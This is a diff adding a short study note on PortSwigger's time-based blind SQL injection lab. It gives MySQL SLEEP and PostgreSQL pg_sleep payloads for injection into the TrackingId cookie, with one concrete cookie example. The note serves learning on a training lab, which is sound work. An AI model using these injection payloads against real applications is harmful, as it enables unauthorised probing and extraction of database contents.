@@ -22,3 +22,28 @@ layout:
     visible: true
 ---
 # Blind SQL Injection by Delays Time Based
+
+### Blind SQL Injection with Time Delays
+
+{% embed url="https://portswigger.net/web-security/sql-injection/blind/lab-time-delays" %}
+
+**Background:** the value of the `TrackingId` cookie is inserted in an executed SQL request **synchronously**. The HTTP response does not directly indicate the result of the query, but we can cause **conditional time** (sleep) to deduce information (time-based blind SQLi).
+
+#### Payloads Provided (to Be Placed After the Legitimate Part of the Cookie, E.g. `TrackingId=<BASE>' <PAYLOAD> -- -`)
+
+* **MySQL** :
+
+```
+' AND SLEEP(10)-- -
+```
+
+* **PostgreSQL** :
+
+```
+' || pg_sleep(10)-- -
+```
+
+> Exemple concret (cookie) :\
+> `TrackingId=abc123' AND SLEEP(10)-- -` (MySQL)
+
+<figure><img src="../../.gitbook/assets/{1F29B9D6-1174-4B25-96AD-4470D154115D}.png" alt=""><figcaption></figcaption></figure>
